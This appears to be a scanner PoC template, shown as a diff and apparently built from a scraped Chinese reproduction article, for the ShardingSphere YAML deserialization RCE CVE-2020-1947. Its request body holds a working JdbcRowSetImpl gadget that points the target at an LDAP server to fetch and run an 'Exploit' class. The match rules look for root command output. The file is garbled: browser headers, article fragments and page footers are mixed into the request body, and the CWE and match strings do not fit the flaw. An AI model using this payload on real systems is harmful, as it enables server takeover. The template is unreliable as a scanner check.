@@ -1,0 +1,186 @@
+Id:
+VulnIde: 'vuln-Tss-6177'
+Name: 'CVE-2020-1947：ShardingSphere RCE 复现【待办】'
+CVEId: 'CVE-2020-1947'
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: '/api/schema'
+    Headers: |-
+      Accept: application/json, text/plain, */*
+      Access-Token: <你自己的token>
+      User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_3)
+    PostData: |-
+      AppleWebKit/537.36 (KHTML, like Gecko) Chrome/80.0.3987.132
+      Safari/537.36
+      Content-Type: application/json;charset=UTF-8
+      Origin: http://127.0.0.1:8088
+      Sec-Fetch-Site: same-origin
+      Sec-Fetch-Mode: cors
+      Referer: http://127.0.0.1:8088/
+      Accept-Encoding: gzip, deflate, br
+      Accept-Language: zh-CN,zh;q=0.9
+      Cookie: XDEBUG_SESSION=PHPSTORM; isNotIncognito=true;
+      _ga=GA1.1.1488028278.1582862509; ki_r=;
+      ki_t=1582862536268%3B1582862536268%3B1582862565588%3B1%3B2
+      {"name":"CVE-2020-
+      1947","ruleConfiguration":"  encryptors:\n    encryptor_aes:\n
+      type: aes\n      props:\n        aes.key.value: 123456abc\n
+      encryptor_md5:\n      type: md5\n  tables:\n    t_encrypt:\n
+      columns:\n        user_id:\n          plainColumn: user_pla
+      in\n          cipherColumn: user_cipher\n          encryptor: en
+      cryptor_aes\n        order_id:\n          cipherColumn: order_ci
+      pher\n          encryptor: encryptor_md5","dataSourceConfigurati
+      on":"!!com.sun.rowset.JdbcRowSetImpl\n  dataSourceName: ldap://1
+      27.0.0.1:1389/Exploit\n  autoCommit: true"}
+      0x06 修复方式
+      请参考以下链接升级到最新版本且修改默认密码
+      https://github.com/apache/incubator-shardingsphere/releases
+      参 考 链 接 ：
+      https://mp.weixin.qq.com/s/1vmXLZ_Dn7_BLDtSlj07Cw
+      键盘推荐
+      阅读原文看更多复现文章
+      Timeline Sec 团队
+      安全路上，与你并肩前行
+      精选留言
+      用户设置不下载评论
+      阅读全文
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=0(root)
+      uid=33(www-data)
+      root:x:0:0
+      root:!:0:0
+      total  
+      <li>total
+      directory listing
+      phpinfo()
+      PHP Version
+      HELLO_RCE
+       System.Runtime
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】CVE-2020-1947：ShardingSphere RCE 复现【待办】
+  
+  【复现要点（语料节选）】
+  %3Cbr%3ECVE-2020-1947：ShardingSphere RCE 复现【待办】，当前文章暂无详细信息,具体详细信息请参考附件内容%3Cbr%3E%3Cbr%3E%3Cp style="line-height: 20px;"%3E
+   %3Cimg style="vertical-align: middle; margin-right: 20px;" src="/css/img/unknown.png"/%3E%3Ca style="font-size:20px; color:#0066cc;" href="/file/file/2024/20240629/CVE20201947ShardingSphereRCE复现待办.pdf|" title="CVE20201947ShardingSphere RCE 复现待办.pdf"%3ECVE20201947ShardingSphere RCE 复现待办.pdf%3C/a%3E %3C/img%3E
+  %3C/p%3E
+  %3Cbr%3E%3Cbr%3E
+  CVE-2020-1947：ShardingSphere RCE 复现
+  原创  fa1ry Timeline Sec 
+  1970-01-01原文
+  收录于话题
+  #漏洞复现文章合集
+  70个
+  点击上方蓝色字体关注我们，一起学安全！
+  本文作者：fa1ry（团队正式成员）
+  本文字数：1101
+  阅读时长：3~4min
+  声明：请勿用作违法用途，否则后果自负
+  0x01 简介
+  Apache ShardingSphere(Incubator) 
+  是一套开源的分布式数据库中间件解决方案组成的生态圈，它由Shar
+  ding-JDBC 、 Sharding-Proxy 和 Sharding-
+  Sidecar （ 规 划 中 ） 这 3 款 相 互 独 立 ， 却 又 能 够 混 合 部 署 配 合 使 用 的
+  产 品 组 成 。 它 们 均 提 供 标 准 化 的 数 据 分 片 、 分 布 式 事 务 和 数 据 库 治 理
+  功能，可适用于如Java同构、异构语言、云原生等各种多样化的应用
+  场景。
+  0x02 漏洞概述
+  2020 年 3 月 11 日 ， 发 现 Apache 
+  ShardingSphere存在远程代码执行漏洞，经过验证的攻击者可以通
+  过提交任意 YAML 代码实现远程代码执行。
+  0x03 影响版本
+  Apache ShardingSphere < 4.0.1
+  0x04 环境搭建
+  1 、 下 载 编 译 shardingsphere-ui
+  下载地址：
+  https://github.com/apache/incubator-
+  shardingsphere/archive/4.0.0.tar.gz
+  解压后构建
+  cd incubator-shardingsphere-
+  
+  【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+  【语料来源】xsssql（xsssql/aid-11948）
+Solution: |-
+  禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=111948
+  https://github.com/apache/incubator-
+  https://archive.apache.org/dist/zookeeper/zookeeper-
+  https://github.com/mbechler/marshalsec
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: CVE-2020-1947：ShardingSphere RCE 复现【待办】
+    Description: |
+      【语料描述】CVE-2020-1947：ShardingSphere RCE 复现【待办】
+      
+      【复现要点（语料节选）】
+      %3Cbr%3ECVE-2020-1947：ShardingSphere RCE 复现【待办】，当前文章暂无详细信息,具体详细信息请参考附件内容%3Cbr%3E%3Cbr%3E%3Cp style="line-height: 20px;"%3E
+       %3Cimg style="vertical-align: middle; margin-right: 20px;" src="/css/img/unknown.png"/%3E%3Ca style="font-size:20px; color:#0066cc;" href="/file/file/2024/20240629/CVE20201947ShardingSphereRCE复现待办.pdf|" title="CVE20201947ShardingSphere RCE 复现待办.pdf"%3ECVE20201947ShardingSphere RCE 复现待办.pdf%3C/a%3E %3C/img%3E
+      %3C/p%3E
+      %3Cbr%3E%3Cbr%3E
+      CVE-2020-1947：ShardingSphere RCE 复现
+      原创  fa1ry Timeline Sec 
+      1970-01-01原文
+      收录于话题
+      #漏洞复现文章合集
+      70个
+      点击上方蓝色字体关注我们，一起学安全！
+      本文作者：fa1ry（团队正式成员）
+      本文字数：1101
+      阅读时长：3~4min
+      声明：请勿用作违法用途，否则后果自负
+      0x01 简介
+      Apache ShardingSphere(Incubator) 
+      是一套开源的分布式数据库中间件解决方案组成的生态圈，它由Shar
+      ding-JDBC 、 Sharding-Proxy 和 Sharding-
+      Sidecar （ 规 划 中 ） 这 3 款 相 互 独 立 ， 却 又 能 够 混 合 部 署 配 合 使 用 的
+      产 品 组 成 。 它 们 均 提 供 标 准 化 的 数 据 分 片 、 分 布 式 事 务 和 数 据 库 治 理
+      功能，可适用于如Java同构、异构语言、云原生等各种多样化的应用
+      场景。
+      0x02 漏洞概述
+      2020 年 3 月 11 日 ， 发 现 Apache 
+      ShardingSphere存在远程代码执行漏洞，经过验证的攻击者可以通
+      过提交任意 YAML 代码实现远程代码执行。
+      0x03 影响版本
+      Apache ShardingSphere < 4.0.1
+      0x04 环境搭建
+      1 、 下 载 编 译 shardingsphere-ui
+      下载地址：
+      https://github.com/apache/incubator-
+      shardingsphere/archive/4.0.0.tar.gz
+      解压后构建
+      cd incubator-shardingsphere-
+      
+      【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+      【语料来源】xsssql（xsssql/aid-11948）
+    Solution: |
+      禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Remote Code Execution (xsssql aid-11948)
+    Description: |
+      [Corpus] Remote Code Execution in the component described by the article (aid-11948). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Never pass untrusted input to command/code execution functions; validate with allowlists; upgrade affected components promptly; restrict runtime account privileges.
+    AffectedProducts: ""
